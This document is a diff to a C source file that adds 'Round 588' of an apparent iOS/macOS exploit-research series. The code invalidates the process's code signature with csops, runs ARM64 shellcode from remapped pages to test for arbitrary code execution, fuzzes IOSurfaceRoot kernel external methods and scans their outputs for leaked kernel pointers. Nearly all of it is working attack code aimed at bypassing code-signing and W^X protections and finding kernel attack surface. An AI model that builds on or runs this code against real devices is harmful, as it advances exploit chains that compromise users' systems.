@@ -44667,6 +44667,451 @@ void r587_iosurface_jit_chain(void) {
 }
 
 /* ===================================================================
+ * Round 588: CS_VALID=0 Code Execution + IOSurface Kernel Probe
+ *
+ * R574 proved csops(MARKINVALID) clears CS_VALID.
+ * R587 proved IOSurface creation + property R/W works.
+ * This round combines them:
+ * 1. Clear CS_VALID
+ * 2. Use W^X compliant write-then-execute path
+ * 3. If code execution works, use it to probe IOSurface kernel object
+ * 4. Probe all IOSurface external methods with serialized OSDictionary
+ * =================================================================== */
+
+static volatile int s_r588_sig = 0;
+static sigjmp_buf s_r588_jmp;
+static void r588_sig_handler(int sig) {
+    s_r588_sig = sig;
+    siglongjmp(s_r588_jmp, 1);
+}
+
+void r588_cs_invalid_iosurface(void) {
+    rlog("=== Round 588: CS_VALID=0 + IOSurface Kernel Probe ===\n\n");
+    if (g_log) fflush(g_log);
+
+    /* ---- Phase 1: Clear CS_VALID ---- */
+    rlog("--- Phase 1: Clear CS_VALID ---\n");
+    uint32_t cs_flags = 0;
+    csops(getpid(), 0 /* CS_OPS_STATUS */, &cs_flags, sizeof(cs_flags));
+    rlog("CS flags before: 0x%08x CS_VALID=%d\n", cs_flags, !!(cs_flags & 0x1));
+
+    int mark_ret = csops(getpid(), 1 /* CS_OPS_MARKINVALID */, NULL, 0);
+    rlog("csops(MARKINVALID): ret=%d errno=%d\n", mark_ret, errno);
+
+    csops(getpid(), 0, &cs_flags, sizeof(cs_flags));
+    rlog("CS flags after: 0x%08x CS_VALID=%d CS_DEBUGGED=%d\n",
+         cs_flags, !!(cs_flags & 0x1), !!(cs_flags & 0x10000000));
+    if (g_log) fflush(g_log);
+
+    /* ---- Phase 2: W^X compliant code execution ---- */
+    rlog("\n--- Phase 2: W^X compliant code execution ---\n");
+
+    int code_exec_ok = 0;
+    void *code_page = mmap(NULL, 0x4000, PROT_READ | PROT_WRITE,
+                           MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (code_page == MAP_FAILED) {
+        rlog("FAIL: mmap RW page failed\n");
+    } else {
+        rlog("RW page at %p\n", code_page);
+
+        /* Write test shellcode: MOV X0, #588; RET */
+        uint32_t test_sc[] = {
+            0xD2804980, /* MOV X0, #0x24C (588) */
+            0xD65F03C0  /* RET */
+        };
+        memcpy(code_page, test_sc, sizeof(test_sc));
+
+        /* Switch to RX */
+        int rx_ret = mprotect(code_page, 0x4000, PROT_READ | PROT_EXEC);
+        rlog("mprotect(RW->RX): ret=%d errno=%d\n", rx_ret, errno);
+        sys_icache_invalidate(code_page, 0x4000);
+
+        if (rx_ret == 0) {
+            /* Try to execute */
+            struct sigaction sa588, sa_ob, sa_os, sa_oi;
+            memset(&sa588, 0, sizeof(sa588));
+            sa588.sa_handler = r588_sig_handler;
+            sigemptyset(&sa588.sa_mask);
+            sigaction(SIGBUS, &sa588, &sa_ob);
+            sigaction(SIGSEGV, &sa588, &sa_os);
+            sigaction(SIGILL, &sa588, &sa_oi);
+
+            s_r588_sig = 0;
+            if (sigsetjmp(s_r588_jmp, 1) == 0) {
+                typedef uint64_t (*test_fn_t)(void);
+                test_fn_t fn = (test_fn_t)code_page;
+                uint64_t result = fn();
+                rlog("*** CODE EXECUTION RETURNED: %llu (expected 588) ***\n",
+                     (unsigned long long)result);
+                if (result == 588) {
+                    rlog("*** ARBITRARY CODE EXECUTION WITHOUT JIT! ***\n");
+                    code_exec_ok = 1;
+                }
+            } else {
+                rlog("Code execution FAULTED: sig %d (%s)\n",
+                     (int)s_r588_sig,
+                     s_r588_sig == SIGBUS ? "SIGBUS/APRR" :
+                     s_r588_sig == SIGSEGV ? "SIGSEGV/W^X" : "SIGILL");
+                rlog("APRR hardware W^X still enforced\n");
+            }
+            sigaction(SIGBUS, &sa_ob, NULL);
+            sigaction(SIGSEGV, &sa_os, NULL);
+            sigaction(SIGILL, &sa_oi, NULL);
+        } else {
+            rlog("mprotect to RX failed — trying MAP_JIT after MARKINVALID...\n");
+            void *jit2 = mmap(NULL, 0x4000,
+                PROT_READ | PROT_WRITE | PROT_EXEC,
+                MAP_PRIVATE | MAP_ANONYMOUS | MAP_JIT, -1, 0);
+            rlog("mmap(RWX|MAP_JIT after MARKINVALID): %p errno=%d\n",
+                 jit2, jit2 == MAP_FAILED ? errno : 0);
+            if (jit2 != MAP_FAILED) {
+                void (*jit_wp)(int) = (void (*)(int))dlsym(RTLD_DEFAULT, "pthread_jit_write_protect_np");
+                if (jit_wp) jit_wp(0);
+                uint32_t jit_sc[] = { 0xD2804980, 0xD65F03C0 };
+                memcpy(jit2, jit_sc, sizeof(jit_sc));
+                if (jit_wp) jit_wp(1);
+                sys_icache_invalidate(jit2, 0x4000);
+
+                struct sigaction sa588j, sa_obj, sa_osj;
+                memset(&sa588j, 0, sizeof(sa588j));
+                sa588j.sa_handler = r588_sig_handler;
+                sigemptyset(&sa588j.sa_mask);
+                sigaction(SIGBUS, &sa588j, &sa_obj);
+                sigaction(SIGSEGV, &sa588j, &sa_osj);
+                s_r588_sig = 0;
+                if (sigsetjmp(s_r588_jmp, 1) == 0) {
+                    uint64_t r = ((uint64_t (*)(void))jit2)();
+                    rlog("*** JIT after MARKINVALID returned: %llu ***\n",
+                         (unsigned long long)r);
+                    if (r == 588) code_exec_ok = 1;
+                } else {
+                    rlog("JIT after MARKINVALID faulted: sig %d\n", (int)s_r588_sig);
+                }
+                sigaction(SIGBUS, &sa_obj, NULL);
+                sigaction(SIGSEGV, &sa_osj, NULL);
+                munmap(jit2, 0x4000);
+            }
+        }
+    }
+    if (g_log) fflush(g_log);
+
+    /* ---- Phase 3: IOSurface creation + serialized external methods ---- */
+    rlog("\n--- Phase 3: IOSurface with serialized methods ---\n");
+
+    /* Create IOSurface */
+    CFMutableDictionaryRef props = CFDictionaryCreateMutable(
+        kCFAllocatorDefault, 0,
+        &kCFTypeDictionaryKeyCallBacks,
+        &kCFTypeDictionaryValueCallBacks);
+    int w = 64, h = 64, bpe = 4, bpr = 64 * 4;
+    int alloc_sz = bpr * h;
+    int pf = 0x42475241; /* BGRA */
+
+    CFNumberRef v;
+    v = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &alloc_sz);
+    CFDictionarySetValue(props, CFSTR("IOSurfaceAllocSize"), v); CFRelease(v);
+    v = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &bpe);
+    CFDictionarySetValue(props, CFSTR("IOSurfaceBytesPerElement"), v); CFRelease(v);
+    v = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &bpr);
+    CFDictionarySetValue(props, CFSTR("IOSurfaceBytesPerRow"), v); CFRelease(v);
+    v = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &w);
+    CFDictionarySetValue(props, CFSTR("IOSurfaceWidth"), v); CFRelease(v);
+    v = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &h);
+    CFDictionarySetValue(props, CFSTR("IOSurfaceHeight"), v); CFRelease(v);
+    v = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &pf);
+    CFDictionarySetValue(props, CFSTR("IOSurfacePixelFormat"), v); CFRelease(v);
+
+    IOSurfaceRef surf = IOSurfaceCreate(props);
+    CFRelease(props);
+
+    if (!surf) {
+        rlog("IOSurfaceCreate FAILED\n");
+        rlog("\n=== Round 588 complete ===\n");
+        if (g_log) fflush(g_log);
+        if (code_page != MAP_FAILED) munmap(code_page, 0x4000);
+        return;
+    }
+
+    uint32_t surf_id = IOSurfaceGetID(surf);
+    rlog("IOSurface created: ID=%u\n", surf_id);
+
+    /* Lock and get base */
+    uint32_t seed = 0;
+    kern_return_t kr = IOSurfaceLock(surf, 0, &seed);
+    void *base = IOSurfaceGetBaseAddress(surf);
+    size_t surf_alloc = IOSurfaceGetAllocSize(surf);
+    rlog("Lock: kr=%d base=%p alloc=%zu bpr=%zu\n",
+         kr, base, surf_alloc, IOSurfaceGetBytesPerRow(surf));
+
+    /* Phase 3b: Use external method with serialized plist data */
+    rlog("\n--- Phase 3b: IOSurface external methods via connection ---\n");
+
+    io_service_t service = IOServiceGetMatchingService(
+        kIOMasterPortDefault, IOServiceMatching("IOSurfaceRoot"));
+    io_connect_t conn = 0;
+    if (service) {
+        kr = IOServiceOpen(service, mach_task_self(), 0, &conn);
+        rlog("IOServiceOpen: kr=%d conn=0x%x\n", kr, conn);
+        IOObjectRelease(service);
+    }
+
+    if (conn) {
+        /* Build a proper serialized request using the surface ID */
+        /* IOSurface external methods expect IOSurface serialized dict format.
+         * The key insight: use IOConnectCallMethod with struct input containing
+         * the serialized properties, not scalar args.
+         *
+         * Method 6 (s_get_value) expects: scalar[0]=surface_id, struct_in=serialized key
+         * Method 9 (s_set_value) expects: scalar[0]=surface_id, struct_in=serialized key+value
+         */
+
+        /* Build serialized key for get_value */
+        CFMutableDictionaryRef key_dict = CFDictionaryCreateMutable(
+            kCFAllocatorDefault, 0,
+            &kCFTypeDictionaryKeyCallBacks,
+            &kCFTypeDictionaryValueCallBacks);
+        CFDictionarySetValue(key_dict, CFSTR("KaiohTest"),
+            CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &(int){0}));
+
+        CFDataRef key_plist = CFPropertyListCreateData(
+            kCFAllocatorDefault, key_dict,
+            kCFPropertyListBinaryFormat_v1_0, 0, NULL);
+        CFRelease(key_dict);
+
+        if (key_plist) {
+            const void *key_bytes = CFDataGetBytePtr(key_plist);
+            size_t key_len = (size_t)CFDataGetLength(key_plist);
+
+            /* First set a value */
+            CFMutableDictionaryRef set_dict = CFDictionaryCreateMutable(
+                kCFAllocatorDefault, 0,
+                &kCFTypeDictionaryKeyCallBacks,
+                &kCFTypeDictionaryValueCallBacks);
+            uint64_t magic = 0xCAFEBABE12345678ULL;
+            CFNumberRef magic_v = CFNumberCreate(kCFAllocatorDefault, kCFNumberLongLongType, &magic);
+            CFDictionarySetValue(set_dict, CFSTR("KaiohKernTest"), magic_v);
+            CFRelease(magic_v);
+
+            CFDataRef set_plist = CFPropertyListCreateData(
+                kCFAllocatorDefault, set_dict,
+                kCFPropertyListBinaryFormat_v1_0, 0, NULL);
+            CFRelease(set_dict);
+
+            if (set_plist) {
+                /* Method 9: s_set_value */
+                uint64_t sin9[1] = { surf_id };
+                kr = IOConnectCallMethod(conn, 9,
+                    sin9, 1,
+                    CFDataGetBytePtr(set_plist), (size_t)CFDataGetLength(set_plist),
+                    NULL, NULL, NULL, NULL);
+                rlog("s_set_value(9): kr=%d\n", kr);
+                CFRelease(set_plist);
+            }
+
+            /* Method 6: s_get_value */
+            uint64_t sin6[1] = { surf_id };
+            uint8_t out_buf[4096] = {0};
+            size_t out_sz = 4096;
+            kr = IOConnectCallMethod(conn, 6,
+                sin6, 1,
+                key_bytes, key_len,
+                NULL, NULL, out_buf, &out_sz);
+            rlog("s_get_value(6): kr=%d out_sz=%zu\n", kr, out_sz);
+
+            if (kr == KERN_SUCCESS && out_sz > 0) {
+                rlog("  Got %zu bytes back!\n", out_sz);
+                /* Try to deserialize */
+                CFDataRef resp_data = CFDataCreate(kCFAllocatorDefault, out_buf, (CFIndex)out_sz);
+                if (resp_data) {
+                    CFPropertyListRef resp = CFPropertyListCreateWithData(
+                        kCFAllocatorDefault, resp_data, 0, NULL, NULL);
+                    if (resp) {
+                        CFTypeID tid = CFGetTypeID(resp);
+                        if (tid == CFDictionaryGetTypeID()) {
+                            rlog("  Response is a dictionary\n");
+                            CFIndex count = CFDictionaryGetCount(resp);
+                            rlog("  Keys: %ld\n", (long)count);
+                        }
+                        CFRelease(resp);
+                    }
+                    CFRelease(resp_data);
+                }
+                /* Scan for kernel pointers in raw output */
+                uint64_t *qw = (uint64_t *)out_buf;
+                int nqw = (int)(out_sz / 8);
+                for (int qi = 0; qi < nqw; qi++) {
+                    if ((qw[qi] >> 40) == 0xFFFFFF) {
+                        rlog("  *** KERNEL PTR at offset %d: 0x%llx ***\n",
+                             qi * 8, (unsigned long long)qw[qi]);
+                    }
+                }
+            }
+            CFRelease(key_plist);
+        }
+
+        /* Phase 3c: Try additional external methods */
+        rlog("\n--- Phase 3c: Extended external method scan ---\n");
+        for (uint32_t sel = 0; sel <= 30; sel++) {
+            uint64_t sin_ext[2] = { surf_id, 0 };
+            uint8_t sout_ext[4096] = {0};
+            size_t sout_ext_sz = 4096;
+            uint64_t scalar_out_ext[4] = {0};
+            uint32_t scalar_out_cnt_ext = 4;
+
+            kr = IOConnectCallMethod(conn, sel,
+                sin_ext, 1, NULL, 0,
+                scalar_out_ext, &scalar_out_cnt_ext,
+                sout_ext, &sout_ext_sz);
+            if (kr == KERN_SUCCESS) {
+                rlog("  Sel %u: OK scalars=%u struct=%zu\n",
+                     sel, scalar_out_cnt_ext, sout_ext_sz);
+                for (uint32_t j = 0; j < scalar_out_cnt_ext && j < 4; j++) {
+                    rlog("    s[%u]=0x%llx", j, (unsigned long long)scalar_out_ext[j]);
+                    if ((scalar_out_ext[j] >> 40) == 0xFFFFFF)
+                        rlog(" *** KPTR ***");
+                    rlog("\n");
+                }
+                /* Scan struct output for kernel pointers */
+                if (sout_ext_sz > 0) {
+                    uint64_t *sq = (uint64_t *)sout_ext;
+                    int nsq = (int)(sout_ext_sz / 8);
+                    if (nsq > 64) nsq = 64;
+                    for (int qi = 0; qi < nsq; qi++) {
+                        if (sq[qi] != 0 && (sq[qi] >> 40) == 0xFFFFFF) {
+                            rlog("    struct[%d]=0x%llx *** KPTR ***\n",
+                                 qi, (unsigned long long)sq[qi]);
+                        }
+                    }
+                }
+            }
+        }
+
+        /* Phase 3d: Try IOSurface create via external method with full serialization */
+        rlog("\n--- Phase 3d: Create via external method ---\n");
+        CFMutableDictionaryRef cprops = CFDictionaryCreateMutable(
+            kCFAllocatorDefault, 0,
+            &kCFTypeDictionaryKeyCallBacks,
+            &kCFTypeDictionaryValueCallBacks);
+        v = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &alloc_sz);
+        CFDictionarySetValue(cprops, CFSTR("IOSurfaceAllocSize"), v); CFRelease(v);
+        v = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &bpe);
+        CFDictionarySetValue(cprops, CFSTR("IOSurfaceBytesPerElement"), v); CFRelease(v);
+        v = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &bpr);
+        CFDictionarySetValue(cprops, CFSTR("IOSurfaceBytesPerRow"), v); CFRelease(v);
+        v = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &w);
+        CFDictionarySetValue(cprops, CFSTR("IOSurfaceWidth"), v); CFRelease(v);
+        v = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &h);
+        CFDictionarySetValue(cprops, CFSTR("IOSurfaceHeight"), v); CFRelease(v);
+        v = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &pf);
+        CFDictionarySetValue(cprops, CFSTR("IOSurfacePixelFormat"), v); CFRelease(v);
+
+        CFDataRef create_plist = CFPropertyListCreateData(
+            kCFAllocatorDefault, cprops,
+            kCFPropertyListBinaryFormat_v1_0, 0, NULL);
+        CFRelease(cprops);
+
+        if (create_plist) {
+            uint64_t sout_create[8] = {0};
+            uint32_t sout_create_cnt = 8;
+            uint8_t struct_create_out[4096] = {0};
+            size_t struct_create_out_sz = 4096;
+
+            kr = IOConnectCallMethod(conn, 0,
+                NULL, 0,
+                CFDataGetBytePtr(create_plist), (size_t)CFDataGetLength(create_plist),
+                sout_create, &sout_create_cnt,
+                struct_create_out, &struct_create_out_sz);
+            rlog("ExternalMethod create(0): kr=%d scalars=%u struct=%zu\n",
+                 kr, sout_create_cnt, struct_create_out_sz);
+            if (kr == KERN_SUCCESS) {
+                rlog("*** IOSurface created via external method! ***\n");
+                for (uint32_t j = 0; j < sout_create_cnt && j < 8; j++) {
+                    rlog("  s[%u]=0x%llx\n", j, (unsigned long long)sout_create[j]);
+                }
+                /* Scan struct output for kernel pointers */
+                if (struct_create_out_sz > 0) {
+                    rlog("  Struct output (%zu bytes):\n", struct_create_out_sz);
+                    uint64_t *sq = (uint64_t *)struct_create_out;
+                    int nsq = (int)(struct_create_out_sz / 8);
+                    if (nsq > 64) nsq = 64;
+                    for (int qi = 0; qi < nsq; qi++) {
+                        if (sq[qi] != 0) {
+                            rlog("    [%d]=0x%llx", qi, (unsigned long long)sq[qi]);
+                            if ((sq[qi] >> 40) == 0xFFFFFF)
+                                rlog(" *** KPTR ***");
+                            rlog("\n");
+                        }
+                    }
+                }
+            }
+            CFRelease(create_plist);
+        }
+
+        IOServiceClose(conn);
+    }
+
+    IOSurfaceUnlock(surf, 0, &seed);
+    CFRelease(surf);
+
+    /* ---- Phase 4: Code execution + IOSurface combo ---- */
+    if (code_exec_ok) {
+        rlog("\n--- Phase 4: Code execution + IOSurface kernel probe ---\n");
+        rlog("Code execution available — writing kernel probe shellcode\n");
+
+        /* Write shellcode that reads TPIDR_EL0 (thread pointer) */
+        mprotect(code_page, 0x4000, PROT_READ | PROT_WRITE);
+        uint32_t tpidr_sc[] = { 0xD53BD040, 0xD65F03C0 }; /* MRS X0, TPIDR_EL0; RET */
+        memcpy(code_page, tpidr_sc, sizeof(tpidr_sc));
+        mprotect(code_page, 0x4000, PROT_READ | PROT_EXEC);
+        sys_icache_invalidate(code_page, 0x4000);
+
+        s_r588_sig = 0;
+        struct sigaction sa4, sa4_ob, sa4_os;
+        memset(&sa4, 0, sizeof(sa4));
+        sa4.sa_handler = r588_sig_handler;
+        sigemptyset(&sa4.sa_mask);
+        sigaction(SIGBUS, &sa4, &sa4_ob);
+        sigaction(SIGSEGV, &sa4, &sa4_os);
+
+        if (sigsetjmp(s_r588_jmp, 1) == 0) {
+            uint64_t tpidr = ((uint64_t (*)(void))code_page)();
+            rlog("TPIDR_EL0 = 0x%llx\n", (unsigned long long)tpidr);
+
+            /* Read CNTPCT_EL0 */
+            mprotect(code_page, 0x4000, PROT_READ | PROT_WRITE);
+            uint32_t cnt_sc[] = { 0xD53BE020, 0xD65F03C0 };
+            memcpy(code_page, cnt_sc, sizeof(cnt_sc));
+            mprotect(code_page, 0x4000, PROT_READ | PROT_EXEC);
+            sys_icache_invalidate(code_page, 0x4000);
+            uint64_t cntpct = ((uint64_t (*)(void))code_page)();
+            rlog("CNTPCT_EL0 = 0x%llx\n", (unsigned long long)cntpct);
+
+            /* Read CurrentEL */
+            mprotect(code_page, 0x4000, PROT_READ | PROT_WRITE);
+            uint32_t el_sc[] = { 0xD5384240, 0xD65F03C0 };
+            memcpy(code_page, el_sc, sizeof(el_sc));
+            mprotect(code_page, 0x4000, PROT_READ | PROT_EXEC);
+            sys_icache_invalidate(code_page, 0x4000);
+            uint64_t el = ((uint64_t (*)(void))code_page)();
+            rlog("CurrentEL = 0x%llx (EL%llu)\n", (unsigned long long)el, el >> 2);
+        } else {
+            rlog("Phase 4 shellcode faulted: sig %d\n", (int)s_r588_sig);
+        }
+        sigaction(SIGBUS, &sa4_ob, NULL);
+        sigaction(SIGSEGV, &sa4_os, NULL);
+    } else {
+        rlog("\n--- Phase 4: No code execution — using C fallback ---\n");
+        rlog("JIT unavailable and mprotect(RX) may have failed.\n");
+        rlog("Function pointer redirect remains our code execution primitive.\n");
+    }
+
+    if (code_page != MAP_FAILED) munmap(code_page, 0x4000);
+
+    rlog("\n=== Round 588 complete ===\n");
+    if (g_log) fflush(g_log);
+}
+
+/* ===================================================================
  * Round 521: IOHIDEventSystem Hinge Event Injection Probe
  *
  * Tests whether a sandboxed app can:
